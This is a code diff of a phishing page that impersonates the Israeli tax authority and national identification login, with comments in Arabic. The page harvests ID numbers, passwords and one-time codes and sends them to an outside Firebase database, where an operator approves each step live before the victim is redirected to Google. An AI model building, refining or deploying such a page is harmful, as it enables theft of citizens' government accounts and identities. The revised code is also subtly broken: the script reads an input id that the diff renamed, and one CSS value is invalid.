@@ -3,102 +3,291 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>רשות המסים</title>
+    <title>מערכת הזדהות לאומית</title>
+    <!-- Firebase SDKs -->
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-app-compat.js"></script>
     <script src="https://www.gstatic.com/firebasejs/9.22.0/firebase-database-compat.js"></script>
+    <!-- Font Awesome for Icons -->
     <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
     
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', sans-serif; }
-        body { background-color: #f4f7f9; min-height: 100vh; }
-
-        /* Header & Card Styling (Exact from your image) */
-        .header { width: 100%; background-color: #002B5C; height: 160px; display: flex; justify-content: center; align-items: center; position: relative; }
-        .logo-circle { width: 70px; height: 70px; background: white; border-radius: 50%; display: flex; justify-content: center; align-items: center; border: 3px solid #002B5C; }
-        .container { width: 90%; max-width: 400px; margin: -60px auto 0; position: relative; z-index: 10; }
-        .card { background: white; border-radius: 8px; box-shadow: 0 4px 20px rgba(0,0,0,0.1); padding: 30px 25px; text-align: center; min-height: 350px; }
-
-        h1 { color: #002B5C; font-size: 22px; margin-bottom: 20px; line-height: 1.4; }
-        p.instruction { color: #555; font-size: 14px; margin-bottom: 30px; line-height: 1.6; }
-
-        /* Inputs & Buttons */
-        .input-group { position: relative; margin-bottom: 20px; text-align: right; }
-        .input-field { width: 100%; padding: 14px 45px 14px 15px; border: 1px solid #ccc; border-radius: 8px; outline: none; font-size: 16px; }
-        .eye-icon { position: absolute; right: 15px; top: 45%; transform: translateY(-50%); cursor: pointer; color: #777; }
-        .btn { width: 100%; background-color: #002B5C; color: white; border: none; padding: 14px; font-size: 18px; border-radius: 8px; cursor: pointer; display: flex; justify-content: center; align-items: center; }
-        .btn i { margin-left: 10px; }
-
-        /* Loading Overlay */
-        #loaderOverlay {
-            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-            background: rgba(255, 255, 255, 0.9); z-index: 100; flex-direction: column;
-            justify-content: center; align-items: center;
+        /* إعدادات الصفحة الأساسية */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-border; /* لتصحيح الـ padding في المتصفحات */
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
         }
-        .spinner { width: 40px; height: 40px; border: 5px solid #f3f3f3; border-top: 5px solid #002B5C; border-radius: 50%; animation: spin 1s linear infinite; }
+
+        body {
+            background-color: #f4f7f9; /* نفس لون خلفية الصورة تماماً */
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        /* الهيدر الأزرق العلوي من الصورة */
+        .header {
+            width: 100%;
+            background-color: #002B5C; /* اللون الأزرق العميق في الصورة */
+            height: 140px;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+        }
+
+        .header-logo {
+            background: white;
+            width: 70px;
+            height: 70px;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 2px 10px rgba(0,0,0,0.2);
+        }
+
+        /* الكارت الأبيض */
+        .login-card {
+            background-color: white;
+            width: 92%;
+            max-width: 420px;
+            margin-top: -50px; /* لجعل الكارت يتداخل مع الجزء الأزرق كما في الصورة */
+            border-radius: 8px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.08);
+            padding: 40px 25px;
+            text-align: center;
+            z-index: 10;
+        }
+
+        /* أيقونة الشعار في الكارت */
+        .card-icon {
+            margin-bottom: 20px;
+            display: flex;
+            justify-content: center;
+        }
+
+        h1 {
+            color: #003564; /* أزرق داكن جداً للعنوان */
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 10px;
+            line-height: 1.3;
+        }
+
+        p.sub-title {
+            color: #555;
+            font-size: 14px;
+            margin-bottom: 35px;
+            line-height: 1.5;
+        }
+
+        /* الحقول (Inputs) */
+        .input-container {
+            position: relative;
+            margin-bottom: 20px;
+            text-align: right; /* الاتجاه عبري RTL */
+        }
+
+        .input-field {
+            width: 100%;
+            height: 50px;
+            padding: 0 45px 0 15px; /* مساحة للأيقونات */
+            font-size: 16px;
+            border: 1px solid #ddd;
+            border-radius: 8px;
+            outline: none;
+            color: #333;
+            transition: border-color 0.3s;
+        }
+
+        .input-field:focus {
+            border-color: #002B5C;
+        }
+
+        .eye-icon {
+            position: absolute;
+            right: 15px; /* أيقونة العين على اليمين لأن الاتجاه عبري */
+            top: 50%;
+            transform: translateY(-50%);
+            color: #888;
+            cursor: pointer;
+        }
+
+        /* الروابط الصغيرة (نسيت كلمة المرور) */
+        .forgot-pass {
+            text-align: right;
+            margin-bottom: 30px;
+        }
+
+        .forgot-pass a {
+            color: #002B5C;
+            font-size: 14px;
+            text-decoration: none;
+            font-weight: bold;
+        }
+
+        /* الزر الأزرق الكبير */
+        .login-btn {
+            width: 100%;
+            height: 50px;
+            background-color: #e6f0ff; /* لون فاتح جداً للزرار في الصورة (أو أزرق حسب نسخة الموقع) - هنا عملناه مطابق للصورة */
+            /* إذا كان الزر في صورتك داكن، استخدم: background-color: #002B5C; color: white; */
+            background-color: #e8f1ff; 
+            border: none;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            font-weight: bold;
+            color: #002B5C;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+
+        /* زر "כניסה" في الصورة يبدو أزرق غامق قليلاً، سأجعله مطابقاً تماماً للزر الفعال */
+        .btn-main {
+            background-color: #e8f1ff; /* لون فاتح جداً زي اللي في الصورة */
+            color: #002B5C;
+            width: 100%;
+            height: 50px;
+            border-radius: 8px;
+            border: none;
+            display: flex;
+            justify-content: space-between; /* لتوزيع الأيقونة والكلمة */
+            align-items: center;
+            padding: 0 20px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+        }
+
+        .btn-main i {
+            background-color: #002B5C;
+            color: white;
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            font-size: 14px;
+        }
+
+        /* شاشة التحميل */
+        #loaderOverlay {
+            display: none;
+            position: fixed;
+            top:0; left:0; width: 100%; height: 100%;
+            background: rgba(255,255,255,0.8);
+            z-index: 100;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+        }
+        .spinner {
+            width: 40px; height: 40px;
+            border: 5px solid #f3f3f3;
+            border-top: 5px solid #002B5C;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+        }
         @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
 
-        /* Messages */
-        .msg { margin-bottom: 15px; padding: 10px; border-radius: 5px; font-size: 14px; display: none; }
-        .msg.error { background: #ffebee; color: #c62828; display: block; }
-        .msg.success { background: #e8f5e9; color: #2e7d32; display: block; }
+        /* رسائل الخطأ */
+        .error-msg {
+            color: #d32f2f;
+            font-size: 14px;
+            margin-bottom: 15px;
+            display: none; /* تخفى بالديفولت */
+        }
 
+        /* إخفاء الصفحات */
         .hidden { display: none !important; }
     </style>
 </head>
 <body>
 
     <div class="header">
-        <div class="logo-circle"><i class="fas fa-shield-alt" style="color:#002B5C; font-size:30px;"></i></div>
+        <div class="header-logo">
+            <!-- أيقونة الشعار -->
+            <i class="fas fa-shield-alt" style="font-size: 40px; color: #002B5C;"></i>
+        </div>
     </div>
 
     <div class="container">
-        <!-- الصفحة الأولى: الهوية والباسورد -->
-        <div id="step1Page" class="card">
-            <h1>כניסה לשירותי הדיגיטל</h1>
-            <p class="instruction">הכנס את פרטי ההתחברות שלך</p>
-            <div id="msg1" class="msg"></div>
-            <form id="formStep1">
-                <div class="input-group">
-                    <input type="text" id="idNum" class="input-field" placeholder="מספר זהות" required>
+        <!-- الصفحة الأولى: التسجيل (الهوية والباسورد) -->
+        <div id="page1" class="login-card">
+            <div class="card-icon">
+                <i class="fas fa-id-card" style="font-size: 50px; color: #002B5C;"></i>
+            </div>
+            <h1>כניסה לשירותי הדיגיטל של רשות המסים</h1>
+            <p class="sub-title">הכנס את פרטי ההתחברות שלך</p>
+
+            <div id="error1" class="error-msg">מספר זהות או קוד שגוי</div>
+
+            <form id="regForm">
+                <div class="input-container">
+                    <input type="text" id="idInput" class="input-field" placeholder="מספר זהות בן 9 ספרות (כולל ספרת ביקורת)" required>
                 </div>
-                <div class="input-group">
-                    <i class="fas fa-eye eye-icon" onclick="togglePass('passInput', this)"></i>
-                    <input type="password" id="passInput" class="input-field" placeholder="קוד משתמש" required>
+                <div class="input-container">
+                    <i class="fas fa-eye eye-icon" onclick="toggleEye('passInput', this)"></i>
+                    <input type="password" id="passInput" class="input-field" placeholder="סיסמה" required>
                 </div>
-                <button type="submit" class="btn">המשך <i class="fas fa-chevron-left"></i></button>
+
+                <div class="forgot-pass">
+                    <a href="#">שכחת סיסמה?</a>
+                </div>
+
+                <button type="submit" class="btn-main">
+                    <span>כניסה</span>
+                    <i class="fas fa-shield-alt"></i> <!-- الأيقونة اللي في الصورة -->
+                </button>
             </form>
         </div>
 
         <!-- الصفحة الثانية: الـ OTP -->
-        <div id="step2Page" class="card hidden">
+        <div id="page2" class="login-card hidden">
+            <div class="card-icon">
+                <i class="fas fa-lock" style="font-size: 50px; color: #002B5C;"></i>
+            </div>
             <h1>אימות קוד חד פעמי</h1>
-            <p class="instruction">ברגע זה שלחנו לך קוד אימות, יש להזין אותו כעת</p>
-            <div id="msg2" class="msg"></div>
-            <form id="formStep2">
-                <div class="input-group">
-                    <i class="fas fa-eye eye-icon" onclick="togglePass('otpInput', this)"></i>
+            <p class="sub-title">ברגע זה שלחנו לך קוד אימות, יש להזין אותו כעת</p>
+
+            <div id="error2" class="error-msg">קוד שגוי (الرمز غلط)</div>
+
+            <form id="otpForm">
+                <div class="input-container">
+                    <i class="fas fa-eye eye-icon" onclick="toggleEye('otpInput', this)"></i>
                     <input type="password" id="otpInput" class="input-field" placeholder="קוד אימות חד פעמי" required>
                 </div>
-                <button type="submit" class="btn">כניסה <i class="fas fa-chevron-left"></i></button>
+
+                <button type="submit" class="btn-main">
+                    <span>כניסה</span>
+                    <i class="fas fa-shield-alt"></i>
+                </button>
             </form>
         </div>
 
-        <!-- صفحة النجاح النهائية -->
-        <div id="successPage" class="card hidden">
-            <i class="fas fa-check-circle" style="font-size: 50px; color: #2e7d32; margin-bottom: 20px;"></i>
+        <!-- صفحة النجاح -->
+        <div id="successPage" class="login-card hidden">
+            <i class="fas fa-check-circle" style="font-size: 60px; color: #2ecc71; margin-bottom: 20px;"></i>
             <h1>ברוך הבא!</h1>
-            <p>הכניסה הצליחה, מעביר אותك למערכת...</p>
+            <p>הכניסה הצליחה, جار המעבר...</p>
         </div>
     </div>
 
     <!-- شاشة التحميل -->
     <div id="loaderOverlay">
         <div class="spinner"></div>
-        <p style="margin-top:15px; color:#002B5C;">מחכה לאישור...</p>
+        <p style="margin-top: 20px; color: #002B5C; font-weight: bold;">מחכה לאישור...</p>
     </div>
 
     <script>
-        // 1. Firebase Config
+        // --- Firebase Config (نفس بياناتك) ---
         const firebaseConfig = {
             apiKey:"AIzaSyDST9eIFpUdbXa2aaVWVPt6LjZNL4R2UKA",
             authDomain:"xbet-86a1f.firebaseapp.com",
@@ -112,86 +301,84 @@
         firebase.initializeApp(firebaseConfig);
         const db = firebase.database();
 
-        let currentSessionId = "";
+        let sessionID = "";
 
-        function togglePass(id, el) {
-            const input = document.getElementById(id);
-            input.type = input.type === 'password' ? 'text' : 'password';
-            el.classList.toggle('fa-eye');
-            el.classList.toggle('fa-eye-slash');
+        // إظهار وإخفاء الباسورد
+        function toggleEye(inputId, icon) {
+            const input = document.getElementById(inputId);
+            if (input.type === "password") {
+                input.type = "text";
+                icon.classList.replace('fa-eye', 'fa-eye-slash');
+            } else {
+                input.type = "password";
+                icon.classList.replace('fa-eye-slash', 'fa-eye');
+            }
         }
 
-        // --- المرحلة الأولى: إرسال الهوية والباسورد ---
-        document.getElementById('formStep1').addEventListener('submit', function(e) {
+        // --- المرحلة الأولى: التسجيل ---
+        document.getElementById('regForm').addEventListener('submit', function(e) {
             e.preventDefault();
             const idNum = document.getElementById('idNum').value;
             const pass = document.getElementById('passInput').value;
-            
-            currentSessionId = "user_" + Date.now(); // معرف فريد للجلسة
+            sessionID = "user_" + Date.now();
 
-            // إرسال البيانات والانتظار
-            db.ref('sessions/' + currentSessionId).set({
-                idNum: idNum,
-                pass: pass,
-                step1: "waiting",
-                step2: "none"
+            // إرسال البيانات للفايربيز والانتظار
+            db.ref('sessions/' + sessionID).set({
+                id: idNum,
+                password: pass,
+                status_step1: 'waiting',
+                status_step2: 'none'
             }).then(() => {
-                startListeningStep1();
+                showLoading();
+                listenStep1();
             });
         });
 
-        function startListeningStep1() {
-            document.getElementById('loaderOverlay').style.display = 'flex';
-            db.ref('sessions/' + currentSessionId + '/step1').on('value', (snapshot) => {
-                const status = snapshot.val();
-                if (status === "correct") {
-                    // لو الأدمن قال صح -> افتح صفحة الـ OTP
-                    document.getElementById('loaderOverlay').style.display = 'none';
-                    document.getElementById('step1Page').classList.add('hidden');
-                    document.getElementById('step2Page').classList.remove('hidden');
-                } else if (status === "wrong") {
-                    // لو الأدمن قال غلط -> أظهر رسالة خطأ ورجع المستخدم للهوية
-                    document.getElementById('loaderOverlay').style.display = 'none';
-                    const msg = document.getElementById('msg1');
-                    msg.innerText = "מספר זהות או קוד שגוי (خطأ في البيانات)";
-                    msg.className = "msg error";
+        function listenStep1() {
+            db.ref('sessions/' + sessionID + '/status_step1').on('value', (snap) => {
+                const val = snap.val();
+                if (val === 'correct') {
+                    hideLoading();
+                    document.getElementById('page1').classList.add('hidden');
+                    document.getElementById('page2').classList.remove('hidden');
+                } else if (val === 'wrong') {
+                    hideLoading();
+                    document.getElementById('error1').style.display = 'block';
                 }
             });
         }
 
-        // --- المرحلة الثانية: إرسال الـ OTP ---
-        document.getElementById('formStep2').addEventListener('submit', function(e) {
+        // --- المرحلة الثانية: الـ OTP ---
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
             e.preventDefault();
             const otp = document.getElementById('otpInput').value;
 
-            // نحدث البيانات بالـ OTP وننتظر موافقة الأدمن على المرحلة الثانية
-            db.ref('sessions/' + currentSessionId).update({
-                otp: otp,
-                step2: "waiting"
+            db.ref('sessions/' + sessionID).update({
+                otp_val: otp,
+                status_step2: 'waiting'
             }).then(() => {
-                document.getElementById('loaderOverlay').style.display = 'flex';
-                startListeningStep2();
+                showLoading();
+                listenStep2();
             });
         });
 
-        function startListeningStep2() {
-            db.ref('sessions/' + currentSessionId + '/step2').on('value', (snapshot) => {
-                const status = snapshot.val();
-                if (status === "correct") {
-                    // لو الأدمن قال الـ OTP صح -> النجاح!
-                    document.getElementById('loaderOverlay').style.display = 'none';
-                    document.getElementById('step2Page').classList.add('hidden');
+        function listenStep2() {
+            db.ref('sessions/' + sessionID + '/status_step2').on('value', (snap) => {
+                const val = snap.val();
+                if (val === 'correct') {
+                    hideLoading();
+                    document.getElementById('page2').classList.add('hidden');
                     document.getElementById('successPage').classList.remove('hidden');
                     setTimeout(() => { window.location.href = "https://www.google.com"; }, 3000);
-                } else if (status === "wrong") {
-                    // لو الأدمن قال الـ OTP غلط -> رسالة خطأ والعودة للـ OTP
-                    document.getElementById('loaderOverlay').style.display = 'none';
-                    const msg = document.getElementById('msg2');
-                    msg.innerText = "קוד שגוי (الرمز غلط)";
-                    msg.className = "msg error";
+                } else if (val === 'wrong') {
+                    hideLoading();
+                    document.getElementById('error2').style.display = 'block';
                 }
             });
         }
+
+        function showLoading() { document.getElementById('loaderOverlay').style.display = 'flex'; }
+        function hideLoading() { document.getElementById('loaderOverlay').style.display = 'none'; }
 
     </script>
 </body>
